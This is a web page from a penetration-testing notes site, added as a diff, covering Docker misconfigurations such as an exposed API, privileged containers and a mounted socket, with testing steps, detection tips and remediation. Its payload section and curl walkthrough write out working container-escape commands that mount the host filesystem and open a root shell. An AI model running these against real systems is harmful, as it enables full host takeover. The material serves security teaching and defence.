@@ -1,0 +1,272 @@
+<!DOCTYPE html>
+<html lang="en" data-theme="dark">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<script>(function(){try{var t=localStorage.getItem("vapt_theme");if(t==="light"||t==="dark")document.documentElement.setAttribute("data-theme",t);}catch(e){}})();</script>
+<title>Docker Misconfigurations — VAPT_Notes</title>
+<link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg%20xmlns%3D%22http%3A//www.w3.org/2000/svg%22%20viewBox%3D%220%200%2024%2024%22%3E%3Crect%20width%3D%2224%22%20height%3D%2224%22%20rx%3D%225%22%20fill%3D%22%230c0f16%22/%3E%3Cpath%20d%3D%22M12%203l7%203v5c0%205-3.2%208.5-7%2010-3.8-1.5-7-5-7-10V6z%22%20fill%3D%22none%22%20stroke%3D%22%2335e0c2%22%20stroke-width%3D%221.8%22%20stroke-linecap%3D%22round%22%20stroke-linejoin%3D%22round%22/%3E%3Cpath%20d%3D%22M9%2012l2%202%204-4%22%20fill%3D%22none%22%20stroke%3D%22%2335e0c2%22%20stroke-width%3D%221.8%22%20stroke-linecap%3D%22round%22%20stroke-linejoin%3D%22round%22/%3E%3C/svg%3E" />
+<link rel="stylesheet" href="../../css/style.css" />
+</head>
+<body>
+  <div class="app-shell">
+    <button type="button" class="sidebar-toggle" id="sidebar-toggle-btn">&#9776; Menu</button>
+    <div class="sidebar-backdrop" id="sidebar-backdrop"></div>
+    <aside class="sidebar" id="sidebar-mount"></aside>
+
+    <main class="content">
+      <h1>Docker Misconfigurations <span class="status-badge full">FULL</span></h1>
+      <p class="page-meta">
+        <span class="category-chip">Cloud / Misconfig</span>
+        Last updated: 2026-11-29
+        <span class="meta-badges"><span class="badge sev-high"><svg class="icon"><use href="#icon-warning"></use></svg><span class="badge-label">Severity:</span> High</span><span class="badge diff-intermediate"><svg class="icon"><use href="#icon-difficulty"></use></svg><span class="badge-label">Difficulty:</span> Intermediate</span></span>
+      </p>
+      <aside class="simple-box">
+        <div class="simple-box-head"><svg class="icon"><use href="#icon-tip"></use></svg> In simple words</div>
+        <p class="simple-def">Docker runs apps inside sealed boxes called containers. Bad settings can let an attacker break out of the box.</p>
+        <div class="simple-grid">
+          <div class="simple-card analogy"><span class="simple-label">Think of it like...</span><p>Apartments in one building. Bad locks mean a tenant can walk into every other flat, and the landlord's office.</p></div>
+          <div class="simple-card example"><span class="simple-label">Real-life example</span><p>The Docker control port is open to the internet with no password. Anyone can start containers and take over the machine.</p></div>
+          <div class="simple-card impact"><span class="simple-label">What can go wrong</span><p>Attackers can control the host computer and every container on it.</p></div>
+        </div>
+      </aside>
+
+      <section class="section">
+        <h2>How the Attack Happens</h2>
+        <ol class="flow">
+          <li class="flow-step who-attacker"><span class="flow-who">1. Attacker</span><span class="flow-what">Finds Docker's control port open to the network.</span></li>
+          <li class="flow-step who-attacker"><span class="flow-who">2. Attacker</span><span class="flow-what">Starts a new container with the host's files mounted in.</span></li>
+          <li class="flow-step who-app"><span class="flow-who">3. Docker</span><span class="flow-what">Asks for no password, so it just obeys.</span></li>
+          <li class="flow-step who-attacker"><span class="flow-who">4. Result</span><span class="flow-what">The attacker controls the whole host machine.</span></li>
+        </ol>
+      </section>
+
+      <div class="quick-ref">
+        <div class="quick-ref-title"><svg class="icon"><use href="#icon-key"></use></svg> Remember These 4 Things</div>
+        <ul><li><svg class="icon"><use href="#icon-tip"></use></svg><span>An open Docker control port (2375/2376) with no password is the same as a root login for anyone.</span></li><li><svg class="icon"><use href="#icon-tip"></use></svg><span>A <code>--privileged</code> container or a mounted Docker socket almost always lets an attacker escape to the host.</span></li><li><svg class="icon"><use href="#icon-tip"></use></svg><span>Old, unpatched base images bake known bugs (CVEs) into every container built from them.</span></li><li><svg class="icon"><use href="#icon-tip"></use></svg><span>Treat the Docker socket like a root password. Anything that can reach it can control the whole host.</span></li></ul>
+      </div>
+
+
+      <section class="section">
+        <h2>Explanation</h2>
+        <p>
+          Docker misconfigurations range from an open, password-free Docker control API to
+          containers given too much power that let them escape to the host computer. These bugs
+          show up often, in the cloud and on company servers. They often lead straight to full
+          control of the host.
+        </p>
+      </section>
+        <div class="callout danger">
+          <svg class="icon"><use href="#icon-danger"></use></svg>
+          <div class="callout-body"><span class="callout-title">A mounted socket is host-level access, not container-level</span><p>A container with <code>/var/run/docker.sock</code> (Docker's control socket) mounted inside is not sealed off from the host. It can ask Docker to start a new container with full access to the host's files. That is the same as a root shell on the host.</p></div>
+        </div>
+
+
+      <section class="section">
+        <h2>How It Works</h2>
+        <ul>
+          <li><strong>Exposed Docker API (2375/2376)</strong> — an unprotected control port, open over the network. Anyone can use it to create and run containers with full host access.</li>
+          <li><strong>Privileged containers</strong> — the <code>--privileged</code> flag or too many <code>--cap-add</code> flags give a container almost the same power as the host. That lets it break out.</li>
+          <li><strong>Mounted Docker socket</strong> — mounting <code>/var/run/docker.sock</code> into a container hands that container control of the whole host's Docker setup.</li>
+          <li><strong>Vulnerable base images</strong> — old images with known bugs (CVEs) already baked in.</li>
+        </ul>
+      </section>
+
+      <section class="section">
+        <h2>Step-by-Step: How To Test For It</h2>
+        <ol class="workflow-steps">
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Check if the Docker control API has no password</span>
+              <p>Port 2375 is the classic password-free Docker API. If it answers, that is a critical finding by itself. Anyone who can reach it can create and run containers with full host access. No login needed.</p>
+            </div>
+          </li>
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Check running containers for a mounted Docker socket</span>
+              <p>Look for <code>/var/run/docker.sock</code> mounted inside a container. On its own that is a risk. Combine it with another bug in that container (SSRF or command injection) and it becomes a full escape path. The other bug gets you code execution. The socket then turns that into control of the host.</p>
+            </div>
+          </li>
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Check images for secrets baked into layers</span>
+              <p>Run <code>docker history --no-trunc &lt;image&gt;</code> to see the command behind each layer. A secret passed as an <code>ARG</code> or <code>ENV</code> often shows up right there. For copied files, like a <code>.env</code>, export the layers with <code>docker save</code> or browse them with <code>dive</code>. Deleting a file in a later layer does not remove it from the earlier one.</p>
+            </div>
+          </li>
+          <li class="workflow-step">
+            <span class="step-num"></span>
+            <div class="step-body">
+              <span class="step-title">Check for containers running as root or privileged</span>
+              <p>Running as root with no need to turns a small break-in into a full host takeover. So does using <code>--privileged</code>. Flag both, even without proof of a working escape. They remove the safety wall containers are meant to give.</p>
+            </div>
+          </li>
+        </ol>
+      </section>
+
+      <section class="section">
+        <h2>Example Payloads</h2>
+        <div class="code-block">
+          <div class="code-block-header"><span>Check for exposed Docker API</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>curl http://&lt;TARGET_HOST&gt;:2375/version</code></pre>
+        </div>
+        <div class="code-block">
+          <div class="code-block-header"><span>List containers via exposed API</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>curl http://&lt;TARGET_HOST&gt;:2375/containers/json</code></pre>
+        </div>
+        <div class="code-block">
+          <div class="code-block-header"><span>Spin up a host-mounting container via exposed API (authorized lab only)</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>docker -H tcp://&lt;TARGET_HOST&gt;:2375 run -v /:/host -it alpine chroot /host sh</code></pre>
+        </div>
+        <div class="code-block">
+          <div class="code-block-header"><span>Escape via mounted docker.sock from inside a container</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>docker -H unix:///var/run/docker.sock run -v /:/host -it alpine chroot /host sh</code></pre>
+        </div>
+        <div class="code-block">
+          <div class="code-block-header"><span>Image vulnerability scan</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>trivy image &lt;IMAGE_NAME&gt;:&lt;TAG&gt;</code></pre>
+        </div>
+        <div class="code-block">
+          <div class="code-block-header"><span>nmap probe for Docker API port</span><button type="button" class="copy-btn">Copy</button></div>
+          <pre><code>nmap -p 2375,2376 -sV &lt;TARGET_HOST&gt;</code></pre>
+        </div>
+      </section>
+
+      <section class="section">
+        <h2>Request/Response Walkthrough: Exploiting an Open Docker API</h2>
+        <p>You do not need Burp here. These are raw <code>curl</code> requests straight to the exposed port. First, confirm it is really open and see what is running.</p>
+        <div class="burp-walkthrough">
+          <div>
+            <div class="burp-panel-header is-request"><svg class="icon"><use href="#icon-request"></use></svg> Request #1 — raw curl, listing containers</div>
+            <div class="code-block">
+              <div class="code-block-header"><span class="dots"><span></span><span></span><span></span></span><span>Raw request</span><button type="button" class="copy-btn">Copy</button></div>
+              <pre><code>curl http://target:2375/containers/json</code></pre>
+            </div>
+            <ul class="burp-annotations">
+              <li><span class="bkey">no Authorization header at all</span><span class="bwhat">Nothing proves who is asking. No token, no certificate, nothing. That missing check is the whole bug.</span></li>
+              <li><span class="bkey">/containers/json</span><span class="bwhat">This is a normal, documented Docker API address. The bug is not the address. It is that the daemon answers over the network with no login required.</span></li>
+            </ul>
+          </div>
+          <div>
+            <div class="burp-panel-header is-response"><svg class="icon"><use href="#icon-response"></use></svg> Response — what you get back</div>
+            <div class="code-block">
+              <div class="code-block-header"><span class="dots"><span></span><span></span><span></span></span><span>Raw response</span><button type="button" class="copy-btn">Copy</button></div>
+              <pre><code>[
+  {
+    "Id": "8f3a9c2e1b77",
+    "Names": ["/prod-api"],
+    "Image": "company/api:latest",
+    "State": "running",
+    "Ports": [{"PrivatePort":8080,"PublicPort":8080,"Type":"tcp"}]
+  },
+  {
+    "Id": "2d1e7f44ab90",
+    "Names": ["/prod-db"],
+    "Image": "postgres:13",
+    "State": "running"
+  }
+]</code></pre>
+            </div>
+            <ul class="burp-annotations">
+              <li><span class="bkey">full JSON array, zero authentication required</span><span class="bwhat">Every running container on the host is listed here, even a production database. No login was needed. This reply alone is already a critical finding.</span></li>
+            </ul>
+          </div>
+          <div>
+            <div class="burp-panel-header is-request"><svg class="icon"><use href="#icon-request"></use></svg> Request #2 — the escalation, creating a host-mounting container</div>
+            <div class="code-block">
+              <div class="code-block-header"><span class="dots"><span></span><span></span><span></span></span><span>Raw request</span><button type="button" class="copy-btn">Copy</button></div>
+              <pre><code>curl -X POST http://target:2375/containers/create \
+  -H "Content-Type: application/json" \
+  -d '{"Image":"alpine","Cmd":["chroot","/host","sh"],"HostConfig":{"Binds":["/:/host"]}}'</code></pre>
+            </div>
+            <ul class="burp-annotations">
+              <li><span class="bkey">"Binds": ["/:/host"]</span><span class="bwhat">This one field mounts the <em>entire host's files</em> into the new container at <code>/host</code>. Combined with <code>chroot /host sh</code>, the next command is a root shell on the real host, not a sealed container.</span></li>
+              <li><span class="bkey">why this matters beyond request #1</span><span class="bwhat">Listing containers only proves the API answers. This request proves the real damage: an open, password-free port 2375 is the same as root access on the host.</span></li>
+            </ul>
+          </div>
+        </div>
+      </section>
+
+      <section class="section">
+        <h2>Different Across Stacks</h2>
+        <div class="stack-grid">
+          <div class="stack-card">
+            <div class="stack-name"><svg class="icon"><use href="#icon-stack"></use></svg> Node.js images</div>
+            <p>An old <code>node:14</code> base image carries its own known bugs (CVEs). These live in the OS files and in Node itself, no matter what your own code does. The daemon and socket risks above apply the same way, whatever language runs inside.</p>
+          </div>
+          <div class="stack-card">
+            <div class="stack-name"><svg class="icon"><use href="#icon-stack"></use></svg> Python images</div>
+            <p>Same pattern with an old <code>python:3.6</code> image. Unsupported Python versions and their base OS layer both build up unpatched bugs over time. <code>docker history</code> and a scanner catch this, no matter what the app does.</p>
+          </div>
+          <div class="stack-card">
+            <div class="stack-name"><svg class="icon"><use href="#icon-stack"></use></svg> Java / PHP images</div>
+            <p>Bigger base images give more room for bugs to pile up. A full JDK or a large PHP-FPM image are examples. The fix is the same for all of these. Use a maintained, regularly-updated base image, and scan it in CI (your build pipeline).</p>
+          </div>
+        </div>
+      </section>
+
+      <section class="section">
+        <h2>Detection Tips</h2>
+        <table class="detect-table">
+          <thead><tr><th>Technique</th><th>What to look for</th></tr></thead>
+          <tbody>
+            <tr><td>Port scan</td><td>Check if ports 2375 (no encryption) or 2376 (with TLS) answer to the Docker API.</td></tr>
+            <tr><td>Container inspection</td><td>From inside a container, check for <code>/var/run/docker.sock</code> and whether <code>CAP_SYS_ADMIN</code> or <code>--privileged</code> is set, using <code>cat /proc/1/status | grep Cap</code>.</td></tr>
+            <tr><td>Image audit</td><td>Scan images for known bugs and secrets baked into layers, using <code>docker history</code>, <code>trivy</code> or <code>dive</code>.</td></tr>
+            <tr><td>Automated</td><td>Use <code>trivy</code>, <code>docker-bench-security</code> or <code>deepfence/ThreatMapper</code>.</td></tr>
+          </tbody>
+        </table>
+      </section>
+
+      <section class="section">
+        <h2>Common WAF/Filter Bypasses</h2>
+        <ul>
+          <li>A normal WAF does not apply here. A real "bypass" is at the network level. One way is reaching the daemon through an internal-only network via SSRF. Another is a reverse proxy that forwards to the Docker API port by mistake.</li>
+          <li>A broken TLS client-certificate check that accepts any certificate. Treat port 2376 as just as risky if certificate checking is broken.</li>
+        </ul>
+      </section>
+        <div class="callout tip">
+          <svg class="icon"><use href="#icon-tip"></use></svg>
+          <div class="callout-body"><span class="callout-title">Port scan first, then check from inside</span><p>A quick nmap scan for 2375/2376 tells you if the daemon can be reached. If you already have a foothold inside a container, run <code>cat /proc/1/status | grep Cap</code> and look for <code>docker.sock</code>. That tells you if this container has its own escape path.</p></div>
+        </div>
+
+
+      <section class="section">
+        <h2>Remediation Guidance</h2>
+        <ul>
+          <li>Never expose the Docker control API over the network without mutual TLS (both sides prove who they are). Prefer a local Unix socket only.</li>
+          <li>Avoid <code>--privileged</code> and mounting <code>docker.sock</code> into containers. Use only the minimum capabilities needed (<code>--cap-drop=ALL</code>, add back only what is required).</li>
+          <li>Run containers as a non-root user. Use read-only file systems where you can. Apply seccomp or AppArmor profiles (extra sandbox rules).</li>
+          <li>Scan images in CI and keep base images patched.</li>
+        </ul>
+      </section>
+
+      <section class="section">
+        <h2>Reference Links</h2>
+        <ul class="ref-list">
+          <li><a href="https://owasp.org/www-project-docker-top-10/" target="_blank" rel="noopener">OWASP — Docker Top 10</a><span class="ref-source">OWASP</span></li>
+          <li><a href="https://docs.docker.com/engine/security/" target="_blank" rel="noopener">Docker — Security documentation</a><span class="ref-source">Docker Docs</span></li>
+          <li><a href="https://nvd.nist.gov/vuln/detail/CVE-2019-5736" target="_blank" rel="noopener">CVE-2019-5736 — runc container breakout vulnerability</a><span class="ref-source">NVD</span></li>
+        </ul>
+      </section>
+      <section class="related-pages">
+        <h2><svg class="icon"><use href="#icon-link"></use></svg> Related Pages</h2>
+        <div class="related-grid"><a class="related-card" href="kubernetes.html"><span>Kubernetes Misconfigurations</span><svg class="icon"><use href="#icon-link"></use></svg></a><a class="related-card" href="aws-s3-iam.html"><span>AWS S3 & IAM Misconfigurations</span><svg class="icon"><use href="#icon-link"></use></svg></a><a class="related-card" href="../cicd/pipeline-misconfig.html"><span>CI/CD Pipeline Misconfigurations</span><svg class="icon"><use href="#icon-link"></use></svg></a></div>
+      </section>
+
+      <div class="mark-understood" data-page-id="docker">
+        <input type="checkbox" id="understood-check" />
+        <label for="understood-check">I've read this and understand how to test for Docker misconfigurations.</label>
+      </div>
+
+    </main>
+  </div>
+
+  <script src="../../js/data.js"></script>
+  <script src="../../js/highlight.js"></script>
+  <script src="../../js/main.js"></script>
+  <script src="../../js/glossary.js"></script>
+</body>
+</html>
